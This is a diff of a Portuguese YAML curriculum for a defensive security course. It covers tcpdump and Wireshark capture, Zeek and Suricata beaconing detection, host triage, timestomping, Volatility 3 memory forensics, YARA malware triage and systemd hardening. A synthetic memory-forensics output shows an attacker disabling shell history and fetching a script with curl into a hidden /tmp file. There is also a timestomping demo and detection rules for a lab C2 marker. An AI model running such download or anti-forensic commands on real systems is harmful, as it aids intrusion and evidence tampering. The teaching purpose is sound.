+    **Threat hunting** é a busca pelo que as regras não pegam. Também parte de uma hipótese ("algum processo do servidor web abre shells?") e termina em achado (vira incidente), detecção nova ou **lacuna de visibilidade** (não havia dado para responder). A técnica mais rentável é a contagem de pilha: agrupe por executável, processo pai, User-Agent ou destino (`sort | uniq -c | sort -n`) e explique os menos frequentes. E meça antes de implantar: 1% de falso positivo sobre milhões de eventos por dia afoga a equipe.
   misconceptions:
     - claim: Uma detecção está pronta quando a regra dispara no teste.
       correction: Falta saber o que ela não pega (pontos cegos), quanto ruído dá em dados normais, quem responde e como. O ADS existe para registrar isso antes da produção.
@@ -1130,18 +1208,24 @@
   prerequisites: [tcp-udp-sockets, dns-ip, defensive-home-lab]
   related: [http-protocol, tls-concepts, network-security-monitoring]
   explanation: |
-    **Onde** você captura decide o que vê: na interface de um host vê o tráfego dele (e o de loopback, se capturar em `lo` ou `any`); numa porta espelhada (SPAN) ou TAP vê o segmento inteiro. Captura só no que é seu ou do seu lab.
+    Onde você captura decide o que vê: na interface de um host, o tráfego dele (e o de loopback, se capturar em `lo` ou `any`); numa porta espelhada (SPAN) ou num TAP, o segmento inteiro. Capture só no que é seu ou do seu lab. O tcpdump, via libpcap, aplica o **filtro de captura** (sintaxe BPF) no kernel, antes de gravar; o Wireshark aplica o **filtro de exibição** depois, sobre o arquivo. Parecem a mesma coisa e não são:
 
-    O **tcpdump** usa a libpcap, e o **filtro de captura** (sintaxe BPF, como `host 192.0.2.10 and port 53`) é aplicado no kernel **antes** de gravar: o que não casa nunca existiu na captura. O **snaplen** (`-s`) corta cada pacote num tamanho; com um snaplen pequeno você tem cabeçalhos e perde a carga útil. `-w arquivo.pcap` grava o binário para análise posterior; `-n` evita resolver nomes (que gera tráfego DNS próprio e atrasa).
+    ```bash
+    # filtro de captura (BPF): roda no kernel; o que não casa nunca é gravado
+    sudo tcpdump -i lo -n -s 0 -w uma-req.pcap 'tcp port 8080'
+    # ao parar com Ctrl+C, leia o resumo: "0 packets dropped by kernel"
+    # lendo o arquivo: horário, origem > destino, flags, tamanho (linha típica, opções TCP omitidas)
+    tcpdump -n -r uma-req.pcap -c 1
+    # 14:02:11.100201 IP 127.0.0.1.51234 > 127.0.0.1.8080: Flags [S], seq 3412004521, win 65495, length 0
+    # filtro de exibição (Wireshark): só esconde linhas; o pacote continua no arquivo
+    #   tcp.flags.syn == 1 && tcp.flags.ack == 0
+    ```
 
-    O **Wireshark** abre o PCAP e aplica **dissectors** por protocolo. O **filtro de exibição** (`dns`, `http.request`, `tcp.flags.syn == 1 && tcp.flags.ack == 0`, `tls.handshake.extensions_server_name`) só esconde linhas; o pacote continua no arquivo. A referência de filtros dá o nome exato de cada campo. Três ferramentas resolvem a maior parte da triagem:
-    - **Statistics > Conversations / Endpoints**: quem fala com quem e quanto;
-    - **Statistics > Protocol Hierarchy**: que protocolos aparecem e em que proporção;
-    - **Follow > TCP Stream**: a conversa remontada na ordem.
+    Se o filtro de captura estiver errado (porta 80 em vez de 8080), a evidência nunca existiu; se o de exibição estiver errado, basta apagá-lo. O snaplen (`-s`) é o mesmo tipo de corte: com um valor pequeno você guarda cabeçalhos e perde a carga útil. `-n` evita resolver nomes, o que geraria tráfego DNS próprio no meio da captura. E se o tcpdump não mostrou um pacote, ele pode ter passado por outra interface ou ter sido descartado com o buffer cheio, que é o que o "dropped by kernel" conta.
 
-    Em **TLS**, o conteúdo é cifrado, mas ainda se vê: IPs e portas, horários e tamanhos, o **SNI** (o nome do servidor pedido no ClientHello) e o certificado em versões anteriores ao TLS 1.3. Padrões de tempo e tamanho continuam visíveis, o que importa para detectar beaconing no próximo tópico. No DNS, consulta e resposta se ligam pelo ID da transação.
+    No Wireshark, os dissectors dão nome a cada campo (a referência de filtros lista todos), e três telas resolvem a maior parte da triagem: Statistics > Conversations e Endpoints (quem fala com quem, e quanto), Statistics > Protocol Hierarchy e Follow > TCP Stream (a conversa remontada na ordem).
 
-    Para treinar com tráfego que você não pode gerar, o malware-traffic-analysis.net publica PCAPs de infecções reais com respostas: abra só numa VM isolada e não extraia arquivos de dentro deles.
+    Em **TLS** o conteúdo é cifrado, mas IPs, portas, horários, tamanhos e o **SNI** (o nome pedido no ClientHello, `tls.handshake.extensions_server_name`) continuam visíveis; o certificado só aparece em claro antes do TLS 1.3. Padrões de tempo e tamanho sobrevivem à cifra, e é deles que a detecção de beaconing do próximo tópico depende.
   misconceptions:
     - claim: Filtro de captura e filtro de exibição são a mesma coisa com sintaxes diferentes.
       correction: O de captura (BPF) descarta no kernel e o pacote nunca é gravado; o de exibição só esconde no Wireshark. Errar o de captura perde evidência para sempre.
@@ -1216,24 +1300,33 @@
   title: Monitoramento de rede com Zeek e Suricata, DNS e beaconing
   status: authored
   objective: Transformar um PCAP em logs de transação com o Zeek, escrever e testar uma regra do Suricata, e detectar beaconing calculando, por par de origem e destino, a regularidade dos intervalos e dos tamanhos das conexões, separando beacons maliciosos de periódicos legítimos.
-  whyItMatters: Ninguém lê pacotes de uma rede inteira. O monitoramento de rede funciona porque ferramentas como o Zeek resumem cada conexão numa linha e o Suricata compara o tráfego com assinaturas. Comando e controle, mesmo cifrado, costuma ter uma regularidade que esses resumos expõem; saber medir essa regularidade é uma das caçadas de rede mais rentáveis.
+  whyItMatters: Comando e controle, mesmo cifrado, costuma ter uma regularidade que os logs de conexão expõem, e medi-la é uma das caçadas de rede mais rentáveis. Sem os resumos do Zeek e as assinaturas do Suricata, ninguém daria conta do volume de uma rede inteira.
   prerequisites: [packet-capture-analysis, alert-triage]
   related: [dns-ip, siem-search-correlation, threat-intel-sharing]
   mathThreads: [probability]
   explanation: |
-    O **Zeek** lê pacotes (ao vivo ou de um PCAP: `zeek -r arquivo.pcap`) e escreve **logs de transação**, um por protocolo. O `conn.log` tem uma linha por conexão: `ts`, `uid` (o identificador que liga a mesma conexão nos outros logs), `id.orig_h`/`id.resp_h`, portas, `duration`, `orig_bytes`/`resp_bytes`, `conn_state` (SF é abertura e fechamento normais) e `history` (letras das flags e dados; maiúsculas para quem iniciou, minúsculas para quem respondeu). O `dns.log`, o `http.log` e o `ssl.log` detalham cada protocolo. Com `LogAscii::use_json=T` os logs saem em JSON.
+    O **Zeek** (`zeek -r arquivo.pcap`) transforma pacotes em logs de transação: o `conn.log` tem uma linha por conexão, com `ts`, `uid` (que liga a mesma conexão ao `dns.log`, `http.log` e `ssl.log`), origem e destino, `duration`, bytes em cada sentido, `conn_state` e `history`. O **Suricata** compara o tráfego com assinaturas, como `alert http any any -> any any (msg:"LAB beacon"; flow:established,to_server; http.uri; content:"/lab-beacon"; sid:1000001; rev:1;)`, e grava os alertas no `eve.json`. Um descreve tudo; o outro aponta o que casou com algo conhecido.
 
-    O **Suricata** é um IDS de assinaturas. Uma regra tem **ação** (alert, pass, drop, reject...), **cabeçalho** (protocolo, origem, direção `->` ou `<>`, destino) e **opções** entre parênteses, separadas por ponto e vírgula, em que a ordem importa: `alert http any any -> any any (msg:"LAB beacon path"; flow:established,to_server; http.uri; content:"/lab-beacon"; sid:1000001; rev:1;)`. Rodando sobre um PCAP, ele grava os alertas no `eve.json`. Os dois se completam: o Zeek descreve tudo, o Suricata aponta o que casou com uma assinatura.
+    Uma assinatura no caminho `/lab-beacon` o atacante troca num minuto. O que custa caro trocar é o ritmo: um implante que "liga para casa" a cada 30 segundos produz, para o mesmo par origem e destino, intervalos concentrados, mesmo com jitter. Dá para medir com a biblioteca padrão do Python (saída observada nos comentários):
 
-    **Beaconing** é o implante "ligando para casa" periodicamente. Para cada par (origem, destino), olhe:
-    - **número de conexões** no período;
-    - **intervalos** entre conexões consecutivas: a mediana e a dispersão (desvio absoluto mediano, ou coeficiente de variação). Um beacon a cada 30 s com jitter de 10% tem intervalos concentrados perto de 30;
-    - **tamanhos**: requisições e respostas quase iguais;
-    - **cobertura do dia**: o padrão segue de madrugada, quando ninguém usa a máquina.
+    ```python
+    from statistics import median, mean, pstdev
 
-    Muita coisa legítima é periódica: NTP, verificação de atualizações, telemetria, sincronização de e-mail. A detecção sozinha não basta: cada candidato precisa de contexto (o destino é conhecido, o processo é esperado?). O RITA, da Active Countermeasures, faz essa pontuação sobre logs do Zeek.
+    def resumo(ts):  # horários (s) das conexões de um par origem → destino
+        iv = [b - a for a, b in zip(ts, ts[1:])]
+        med = median(iv)
+        mad = median(abs(x - med) for x in iv)
+        return med, mad, round(pstdev(iv) / mean(iv), 2)
 
-    No **DNS**, os sinais clássicos são muitos NXDOMAIN de um host, subdomínios longos e com cara de aleatórios (dados codificados) e volume alto de consultas TXT para um mesmo domínio, que sugerem túnel. No ATT&CK, isso está em T1071 (Application Layer Protocol); no D3FEND, a contramedida é D3-NTA.
+    print(resumo([0, 31, 59, 92, 120, 151, 179, 210, 242, 270]))   # beacon
+    # (31, 2, 0.06)
+    print(resumo([0, 4, 95, 101, 340, 352, 610, 615, 980, 1400]))  # uso humano
+    # (91, 87, 1.01)
+    ```
+
+    A **mediana** dos intervalos dá o período; o desvio absoluto mediano (MAD) e o coeficiente de variação dão a regularidade: 2 s e 0,06 no beacon contra 87 s e 1,01 no uso humano. Mediana e MAD são robustos: um intervalo enorme (a máquina dormiu) mexe pouco neles, enquanto média e desvio padrão se deslocam. Some tamanhos de requisição quase iguais e atividade que segue de madrugada. O RITA, da Active Countermeasures, faz essa pontuação sobre logs do Zeek.
+
+    A armadilha é que muita coisa legítima é periódica: NTP, atualizações, telemetria, sincronização de e-mail. A periodicidade gera candidatos; a decisão vem do contexto (o destino é conhecido? o processo é esperado?). No DNS, os sinais clássicos são muitos NXDOMAIN de um host, subdomínios longos com cara de aleatórios e muitas consultas TXT para um mesmo domínio, que sugerem túnel. No ATT&CK isso é T1071; no D3FEND, a contramedida é a D3-NTA.
   misconceptions:
     - claim: Tráfego periódico é sinal de malware.
       correction: Muito software legítimo é periódico (NTP, atualizações, telemetria). A periodicidade gera candidatos; a decisão vem do contexto do destino, do processo e do horário.
@@ -1308,23 +1401,30 @@
   section: endpoint-forensics
   title: Triagem de host, linha do tempo e cadeia de custódia
   status: authored
-  objective: Fazer a triagem ao vivo de um host Linux seguindo a ordem de volatilidade, registrando cada comando com horário e hash da saída, montar uma linha do tempo de sistema de arquivos a partir dos horários MAC (com fls e mactime numa imagem) e manter um registro de cadeia de custódia.
-  whyItMatters: Na primeira hora de um incidente, o que se coleta e em que ordem decide o que dá para provar depois. Desligar a máquina apaga memória e conexões; rodar comandos sem registro muda o sistema sem deixar rastro de quem mudou. Uma triagem disciplinada e uma linha do tempo confiável transformam suspeita em sequência de fatos.
+  objective: Fazer a triagem ao vivo de um host Linux na ordem de volatilidade, registrando cada comando com horário e hash da saída, montar uma linha do tempo de sistema de arquivos com fls e mactime numa imagem e manter um registro de cadeia de custódia.
+  whyItMatters: Na primeira hora de um incidente, o que se coleta e em que ordem decide o que dá para provar depois. Desligar a máquina apaga memória e conexões, e rodar comandos sem registro muda o sistema sem deixar rastro de quem mudou.
   prerequisites: [linux-audit-telemetry, filesystems, alert-triage]
   related: [incident-response-basics, memory-forensics, processes-syscalls]
   explanation: |
-    A **ordem de volatilidade** da RFC 3227 manda coletar do mais volátil para o menos: registradores e cache; tabela de rotas, cache ARP, tabela de processos, estatísticas do kernel e **memória**; sistemas de arquivos temporários; **disco**; logs remotos; configuração física e topologia; mídia de arquivo. Na prática de triagem: memória e processos e conexões primeiro, depois `/tmp` e `/dev/shm`, depois o disco.
+    Toda coleta num host vivo altera o que está coletando: carrega bibliotecas, atualiza horários, ocupa memória. A disciplina da triagem é escolher a ordem e registrar cada passo. A **ordem de volatilidade** da RFC 3227 manda ir do mais volátil ao menos volátil; num Linux, isso vira memória, processos e conexões primeiro (`ps -eo pid,ppid,user,lstart,cmd --forest`, `ss -tupan`, `ls -l /proc/*/exe | grep deleted`), depois `/tmp` e `/dev/shm`, depois o disco (logins, timers e cron, `authorized_keys`, `find / -xdev -newermt '<data>'`). Use binários confiáveis, grave a saída fora do disco analisado e anote cada comando com horário em UTC e o `sha256sum` da saída.
 
-    **Todo comando de coleta altera o sistema**: carrega bibliotecas, atualiza horários de acesso, ocupa memória. Por isso:
-    - use binários confiáveis (de mídia somente leitura, se o host pode estar comprometido);
-    - grave a saída fora do disco analisado (pendrive, compartilhamento, `nc` para outra máquina do lab);
-    - registre cada comando com horário em UTC e calcule `sha256sum` de cada arquivo de saída.
+    A linha do tempo de sistema de arquivos usa os horários de cada inode, e eles não são igualmente confiáveis. Um arquivo com data forjada, em saída observada num btrfs:
 
-    Comandos de triagem num Linux: `ps -eo pid,ppid,user,lstart,cmd --forest` (árvore de processos), `ss -tupan` (conexões e quem as abriu), `ls -l /proc/*/exe 2>/dev/null | grep deleted` (processo rodando de binário apagado), `last -F` e `journalctl` (logins), `systemctl list-timers --all` e `/etc/cron*` (persistência agendada), `~/.ssh/authorized_keys` de cada usuário e `find / -xdev -newermt '<data>'` (arquivos modificados desde o início suspeito).
+    ```bash
+    $ echo x > lab-ferramenta; sleep 1
+    $ touch -d '2020-01-01 03:00 UTC' lab-ferramenta      # timestomping
+    $ TZ=UTC stat --printf 'mtime  %y\natime  %x\nctime  %z\nbirth  %w\n' lab-ferramenta
+    mtime  2020-01-01 03:00:00.000000000 +0000
+    atime  2020-01-01 03:00:00.000000000 +0000
+    ctime  2026-12-14 12:35:41.885186796 +0000
+    birth  2026-12-14 12:35:40.878183069 +0000
+    ```
 
-    A **linha do tempo** de sistema de arquivos usa os horários de cada inode: **mtime** (conteúdo mudou), **atime** (acesso; pouco confiável, pois montagens com `relatime` só o atualizam às vezes), **ctime** (metadados mudaram) e, em sistemas de arquivos que guardam, **crtime/birth**. `touch -d` reescreve mtime e atime, mas o ctime registra o momento do `touch`: é o que denuncia **timestomping** num Linux. Numa imagem de disco, o `fls -r -m /` gera um *body file* com esses horários (inclusive de arquivos apagados cujo nome ainda está no diretório), e o `mactime -b` ordena tudo numa linha do tempo. O Plaso estende isso para uma super timeline com logs e outros artefatos.
+    O `touch -d` reescreveu o **mtime** (conteúdo) e o atime (acesso), mas o **ctime** (metadados) registrou o momento do próprio touch, e o birth (crtime, quando o sistema de arquivos guarda) mostra quando o arquivo nasceu. Um mtime de 2020 com ctime de hoje é a assinatura do timestomping num Linux. O atime engana de outro jeito: com `relatime`, ele só é atualizado às vezes.
 
-    A **cadeia de custódia** é um registro de cada evidência: o que é, de onde veio, quem coletou, quando (UTC), hash, onde está guardada e cada transferência. Se o hash mudou ou há lacuna no registro, a evidência perde valor.
+    Numa imagem de disco, o `fls -r -m /` gera um body file com esses horários, inclusive de arquivos apagados cujo nome ainda está no diretório, e o `mactime -b` ordena tudo numa linha do tempo; o Plaso estende isso para uma super timeline com logs e outros artefatos.
+
+    A **cadeia de custódia** amarra tudo: para cada evidência, o que é, de onde veio, quem coletou, quando (UTC), o hash, onde está guardada e cada transferência. Hash que mudou ou lacuna no registro tira o valor da evidência.
   misconceptions:
     - claim: O primeiro passo num host suspeito é desligá-lo para preservar a evidência.
       correction: Desligar apaga a memória, as conexões e os processos, que estão no topo da ordem de volatilidade. Isole da rede se precisar conter, colete o volátil e só então decida.
@@ -1401,24 +1501,30 @@
   title: Forense de memória com Volatility 3
   status: authored
   objective: Adquirir a memória de uma VM Linux de lab com o AVML, preparar a tabela de símbolos do kernel exato e usar plugins do Volatility 3 (banners, linux.pslist, linux.pstree, linux.bash, linux.ip.Addr, linux.malfind) para reconstruir processos, comandos e rede, comparando com o que o sistema mostrava ao vivo.
-  whyItMatters: "Muita coisa só existe na memória: processos rodando de binários apagados, comandos digitados que não foram gravados no histórico em disco, conexões abertas, código injetado. A análise de memória também é independente do sistema investigado, que pode estar mentindo para o ps. É a parte da forense que mais assusta iniciantes e a que mais revela."
+  whyItMatters: "Muita coisa só existe na memória: processos de binários apagados, comandos que nunca foram para o histórico em disco, conexões abertas, código injetado. E a análise não depende do sistema investigado, que pode estar mentindo para o ps."
   prerequisites: [host-triage-timeline, virtual-memory]
   related: [processes-syscalls, malware-triage-yara]
   explanation: |
-    Uma imagem de memória é uma cópia da RAM física. O kernel guarda nela as estruturas que descrevem o sistema: a lista de tarefas (`task_struct`) com cada processo, os mapeamentos de memória de cada um, sockets, módulos carregados. O Volatility lê essas estruturas **sem pedir nada ao sistema investigado**: se um rootkit esconde um processo do `ps`, a estrutura pode continuar na memória.
+    Uma imagem de memória é uma cópia da RAM física, e nela o kernel guarda as estruturas que descrevem o sistema: a lista de tarefas (`task_struct`), os mapeamentos de memória de cada processo, sockets, módulos. O **Volatility 3** lê essas estruturas direto, sem perguntar nada ao sistema investigado; se um rootkit esconde um processo do `ps`, a estrutura pode continuar lá. O fluxo numa VM Linux de lab:
 
-    **Aquisição.** O Volatility não adquire memória; o tutorial de Linux aponta o **AVML** (da Microsoft), que roda em espaço de usuário e grava a imagem num arquivo. Grave fora do disco analisado quando puder, calcule o hash e registre na cadeia de custódia. A aquisição de uma máquina viva leva tempo, e a memória muda enquanto é lida ("smear"): estruturas podem sair inconsistentes.
+    ```bash
+    # 1. aquisição: o Volatility só analisa; quem copia a RAM é o AVML (da Microsoft)
+    sudo ./avml /mnt/evidencia/memoria.lime && sha256sum /mnt/evidencia/memoria.lime
+    # 2. que kernel está na imagem? É dele que vem a tabela de símbolos exigida
+    python3 vol.py -f memoria.lime banners
+    # 3. com o ISF do kernel exato em volatility3/symbols/, os plugins leem as estruturas
+    python3 vol.py -f memoria.lime linux.pslist
+    python3 vol.py -f memoria.lime linux.bash
+    # PID   Process  CommandTime          Command     (saída resumida, valores sintéticos)
+    # 2210  bash     2026-12-10 06:40:12  export HISTFILE=/dev/null
+    # 2210  bash     2026-12-10 06:40:19  curl -s http://192.0.2.10/x.sh -o /tmp/.x
+    ```
 
-    **Símbolos.** Para interpretar as estruturas, o Volatility 3 precisa de uma **tabela de símbolos (ISF)** do **kernel exato** da imagem. O plugin `banners` lê a versão do kernel da própria imagem; com ela, procure um ISF pronto (o tutorial cita o repositório volatility3-symbols) ou gere um a partir dos símbolos de depuração do kernel (o `dwarf2json` converte DWARF para o JSON do Volatility). O ISF vai para `volatility3/symbols`. Sem o ISF certo, os plugins de Linux falham.
+    O passo 2 é o que mais trava iniciantes. Para interpretar as estruturas, o Volatility 3 precisa de uma **tabela de símbolos (ISF)** do kernel exato da imagem: o `banners` lê a versão, e você procura um ISF pronto ou gera um com o `dwarf2json` a partir dos símbolos de depuração do kernel. Sem o ISF certo, os plugins de Linux falham.
 
-    **Plugins** (forma: `python3 vol.py -f memoria.lime <plugin>`):
-    - `linux.pslist` percorre a lista de tarefas; `linux.pstree` mostra a hierarquia;
-    - `linux.bash` recupera o histórico de comandos da memória dos processos bash, inclusive o que não foi gravado no arquivo;
-    - `linux.ip.Addr` e `linux.ip.Link` mostram endereços e interfaces;
-    - `linux.malfind` aponta regiões de memória executáveis suspeitas (onde código injetado costuma morar).
-    No Windows, os equivalentes começam com `windows.` (`windows.pslist`, `windows.pstree`, `windows.netscan`, `windows.malfind`).
+    O `linux.bash` mostra por que a memória importa: ele recupera o histórico guardado na memória dos processos bash, inclusive comandos que nunca chegaram ao arquivo de histórico em disco, como os digitados depois de `HISTFILE=/dev/null`. O `linux.pstree` dá a hierarquia, o `linux.ip.Addr` os endereços e o `linux.malfind` as regiões executáveis suspeitas, onde código injetado costuma morar. No Windows, os equivalentes começam com `windows.` (`windows.pslist`, `windows.netscan`, `windows.malfind`).
 
-    O método é comparar: o que a triagem ao vivo mostrou (ps, ss) contra o que a memória mostra. Diferenças são pistas, ou efeitos do smear; documente as duas hipóteses.
+    A armadilha é tratar a imagem como um instante. Adquirir a memória de uma máquina viva leva segundos ou minutos, e ela muda enquanto é lida (**smear**): um processo pode sair no meio, e listas podem ficar inconsistentes. O método é comparar o que a triagem ao vivo mostrou (ps, ss) com o que a memória mostra e, para cada diferença, documentar as duas hipóteses: pista ou smear.
   misconceptions:
     - claim: O Volatility tira a imagem de memória.
       correction: Ele só analisa. A aquisição é feita por outra ferramenta (AVML no Linux, por exemplo) ou pelo hipervisor.
@@ -1495,30 +1601,42 @@
   section: malware
   title: Triagem de malware e regras YARA
   status: authored
-  objective: Fazer a triagem estática de um arquivo sem executá-lo (tipo, hashes, strings, cabeçalhos), saber quando e como a análise dinâmica exige uma sandbox isolada, escrever regras YARA testadas contra um conjunto limpo para medir falso positivo, e explicar a diferença entre IOC e TTP com o próprio experimento.
-  whyItMatters: Em incidentes aparece um arquivo suspeito, e a pergunta "o que é isso e onde mais está?" precisa de resposta rápida e segura. Uma triagem estática responde muito sem risco; uma regra YARA boa procura o arquivo em todos os hosts. Uma regra ruim ou um arquivo executado fora de sandbox criam um segundo incidente.
+  objective: Fazer a triagem estática de um arquivo sem executá-lo, escrever regras YARA testadas contra um conjunto limpo para medir falso positivo, saber quando a análise dinâmica exige uma sandbox isolada e separar IOC de TTP com o próprio experimento.
+  whyItMatters: Em incidentes aparece um arquivo suspeito, e a pergunta "o que é isso e onde mais está?" precisa de resposta rápida e segura. A triagem estática responde muito sem risco e uma regra YARA boa procura o arquivo em todos os hosts; uma regra ruim ou uma execução fora de sandbox cria um segundo incidente.
   prerequisites: [host-triage-timeline]
   related: [memory-forensics, threat-intel-sharing, soc-detection-response-model]
   explanation: |
-    **Triagem estática** é examinar sem executar:
-    - `file` diz o formato pelo conteúdo (ELF, PE, script), não pela extensão;
-    - `sha256sum` identifica o arquivo exato, útil para buscar e compartilhar, mas frágil: mudar um byte muda o hash inteiro (a base da Pyramid of Pain);
-    - `strings -n 8` mostra texto embutido: URLs, caminhos, mensagens, nomes de funções;
-    - `readelf -h`/`readelf -d` (ou ferramentas de PE no Windows) mostram arquitetura, ponto de entrada e bibliotecas;
-    - alta entropia em trechos grandes sugere compressão ou cifra (empacotamento).
+    Triagem estática é examinar um arquivo sem executá-lo. Num programa C que você mesmo compilou, em duas versões que diferem num único caractere da mensagem de uso, a saída observada foi:
 
-    **Análise dinâmica** é executar e observar (processos, arquivos, rede, com strace, auditd, Sysmon). Só numa **VM isolada**: sem rede ou com rede simulada, sem pastas compartilhadas, com snapshot para restaurar, nunca no host nem em container. No ramo, o "malware" é seguro: o **arquivo de teste EICAR** (68 caracteres ASCII que antivírus tratam como vírus sem ser um) e binários que você mesmo compila. Amostras reais ficam para depois, com uma distribuição como o REMnux e o isolamento revisado.
+    ```bash
+    $ sha256sum amostra-v1 amostra-v2 | cut -c1-16,65-
+    8144687de78589d0  amostra-v1
+    fbf71a432f51c6e8  amostra-v2
+    $ file -b amostra-v1 | cut -d, -f1-2
+    ELF 64-bit LSB pie executable, x86-64
+    $ strings -n 8 amostra-v2 | grep lab-c2
+    lab-c2-config:v1
+    ```
 
-    **YARA** descreve famílias de arquivo por conteúdo. Uma regra tem `meta` (opcional), `strings` e uma `condition` obrigatória:
-    - strings de texto (`"lab-marcador"`), com modificadores `nocase`, `wide` (dois bytes por caractere, comum em binários Windows), `ascii`, `fullword`;
-    - strings hexadecimais com curingas e saltos (`{ 7F 45 4C 46 ?? ?? [2-4] 00 }`);
-    - expressões regulares (`/lab-[0-9]{3}/`);
-    - condições como `any of them`, `2 of ($a*)`, `filesize < 1MB`, `uint32(0) == 0x464C457F` (cabeçalho ELF).
-    `yara -s regra.yar alvo` mostra as strings que casaram; `-r` varre diretórios.
+    O hash identifica o arquivo exato, ótimo para buscar e compartilhar, e muda inteiro com um byte (aqui, 21 bytes diferiram: o caractere trocado e o build ID que o linker recalcula). É a base da Pyramid of Pain. A string de configuração, que o autor precisa manter para o programa funcionar, sobrevive à recompilação. O `file` diz o formato pelo conteúdo, não pela extensão; `readelf -h` mostra arquitetura e ponto de entrada; trechos grandes de alta entropia sugerem empacotamento.
 
-    O risco de uma regra YARA é ser genérica demais. Antes de usá-la, rode contra um **conjunto limpo** (por exemplo, `/usr/bin` da sua VM) e conte os falsos positivos. E compare com o hash: uma regra baseada em strings que o autor do malware precisa manter (uma configuração, um protocolo) sobrevive a recompilações; o hash não sobrevive a um byte.
+    O **YARA** transforma essa observação em regra de conteúdo:
 
-    **IOC x TTP**: hash, IP, domínio e string são indicadores de comprometimento (IOCs), úteis e efêmeros; o comportamento (criar uma conta privilegiada, fazer beacon a cada 30 s) é TTP e dura mais. Uma boa triagem de arquivo termina com os dois.
+    ```
+    rule lab_c2_config
+    {
+        strings:
+            $cfg = "lab-c2-config:" ascii
+        condition:
+            uint32(0) == 0x464C457F and filesize < 1MB and $cfg
+    }
+    ```
+
+    A `condition` é obrigatória, e `uint32(0) == 0x464C457F` exige o cabeçalho ELF. As strings aceitam modificadores (`nocase`, `fullword`, `wide` para dois bytes por caractere, comum em binários Windows), hexadecimais com curingas e saltos (`{ 7F 45 4C 46 ?? [2-4] 00 }`) e expressões regulares. `yara -s` mostra o que casou, e `-r` varre diretórios.
+
+    O risco é a regra genérica demais: antes de usá-la, rode contra um **conjunto limpo** (o `/usr/bin` da VM) e conte os falsos positivos. Análise dinâmica, executar para observar processos, arquivos e rede, só em VM isolada, sem rede ou com rede simulada e com snapshot; container compartilha o kernel e não serve. No ramo, o "malware" é seguro: binários seus e o arquivo de teste EICAR.
+
+    No fim, separe os **IOCs** (hash, IP, domínio, string: úteis e efêmeros) dos TTPs (o comportamento, que dura mais). Uma boa triagem entrega os dois.
   misconceptions:
     - claim: O hash é a melhor forma de detectar um malware conhecido.
       correction: "É a mais precisa e a mais frágil: recompilar ou mudar um byte gera outro hash. Regras de conteúdo (YARA) e de comportamento duram mais."
@@ -1595,22 +1713,37 @@
   title: Hardening, menor privilégio e linha de base
   status: authored
   objective: Reduzir a superfície de ataque de um servidor Linux do lab (serviços, SSH, sudo, SUID, isolamento de unidades do systemd), medir antes e depois com Lynis e systemd-analyze, usar um CIS Benchmark como referência e transformar a configuração endurecida numa linha de base monitorada.
-  whyItMatters: Detecção sem prevenção vira enxugar gelo. Cada serviço desnecessário, permissão de sudo larga ou binário SUID é um caminho a mais para o atacante, e cada um deles gera alertas que o SOC precisa triar. Hardening medido e com linha de base diminui o que pode dar errado e torna a mudança inesperada detectável.
+  whyItMatters: Cada serviço desnecessário, regra de sudo larga ou binário SUID é um caminho a mais para o atacante e uma fonte a mais de alertas para triar. Hardening medido e com linha de base diminui o que pode dar errado e torna detectável a mudança inesperada.
   prerequisites: [authorization, linux-audit-telemetry]
   related: [filesystem-permissions, containers-deployment, vulnerability-management]
   explanation: |
-    Hardening tem duas metas: **reduzir a superfície** (menos coisa exposta) e **reduzir o raio de dano** (o que cada coisa comprometida consegue fazer). O **menor privilégio** é a segunda meta aplicada a contas, processos e serviços.
+    Hardening tem duas metas: reduzir a **superfície** (menos coisa exposta) e reduzir o **raio de dano** (o que cada parte comprometida consegue fazer). O menor privilégio é a segunda meta aplicada a contas, processos e serviços. Num Linux, os pontos de maior retorno são poucos: o que escuta em rede (`ss -tlnp`), o SSH (`PasswordAuthentication no`, `PermitRootLogin no`, validados com `sshd -t` antes de recarregar), o sudo (regras por comando, nunca `NOPASSWD: ALL`), os binários SUID (`find / -xdev -perm -4000 -type f`) e o isolamento de cada serviço pelo systemd. Este último dá para medir numa unidade de lab:
 
-    No Linux do lab, os pontos de maior retorno:
-    - **serviços**: `ss -tlnp` lista o que escuta; o que não é usado é desligado (`systemctl disable --now`);
-    - **SSH**: `PasswordAuthentication no` e `PermitRootLogin no` em `sshd_config`, valide com `sshd -t` antes de recarregar;
-    - **sudo**: regras mínimas por comando, sem `NOPASSWD: ALL`; `sudo -l -U usuario` mostra o que cada um pode;
-    - **SUID/SGID**: `find / -xdev -perm -4000 -type f` lista binários que rodam com o dono; cada um precisa de motivo;
-    - **isolamento de serviços**: o systemd oferece diretivas como `NoNewPrivileges=`, `ProtectSystem=`, `ProtectHome=`, `PrivateTmp=`; `systemd-analyze security <unidade>` dá uma nota de exposição que você pode baixar.
+    ```diff
+     [Service]
+     ExecStart=/usr/bin/python3 -m http.server 8080
+    +DynamicUser=yes
+    +NoNewPrivileges=yes
+    +ProtectSystem=strict
+    +ProtectHome=yes
+    +PrivateDevices=yes
+    +CapabilityBoundingSet=
+    +RestrictAddressFamilies=AF_INET AF_INET6
+    +SystemCallFilter=@system-service
+    ```
 
-    Referências prescritivas evitam reinventar: os **CIS Benchmarks** são guias de configuração por produto (Ubuntu, Windows, Docker, Kubernetes, AWS...), distribuídos em PDF gratuitamente para uso não comercial depois de um cadastro; os **CIS Controls** dão a ordem de prioridade num programa de defesa. Auditores automáticos como o **Lynis** e o **OpenSCAP** checam muitos itens e dão uma lista para agir; cada item que você decidir não aplicar vira uma **exceção documentada**.
+    ```bash
+    $ systemd-analyze security --offline=yes lab-web.service    # antes do diff
+    → Overall exposure level for lab-web.service: 9.4 UNSAFE
+    $ systemd-analyze security --offline=yes lab-web.service    # depois
+    → Overall exposure level for lab-web.service: 3.5 OK
+    ```
 
-    O fim do hardening é uma **linha de base**: a configuração aprovada, versionada, e um monitor de desvio. Com o auditd, uma watch em `/etc/ssh/sshd_config` e `/etc/sudoers.d/` transforma "alguém afrouxou o SSH" num evento. No D3FEND, isso é a tática Harden; no ATT&CK, aparece como Mitigations das técnicas.
+    Na saída observada (systemd 262), a nota caiu porque o serviço passou a rodar com um usuário criado na hora, sem capacidades, sem poder ganhar privilégio, com o sistema de arquivos só para leitura e só com as syscalls de um serviço comum. Se ele for comprometido, o raio de dano é outro. A nota é uma heurística que muda entre versões; o teste que vale é o serviço continuar funcionando e o abuso falhar.
+
+    Ninguém precisa inventar a lista: os **CIS Benchmarks** são guias de configuração por produto (PDF gratuito para uso não comercial, com cadastro), e auditores como Lynis e OpenSCAP checam muitos itens de uma vez. Aplicar tudo às cegas quebra sistemas; cada item não aplicado vira exceção documentada, com motivo e dono.
+
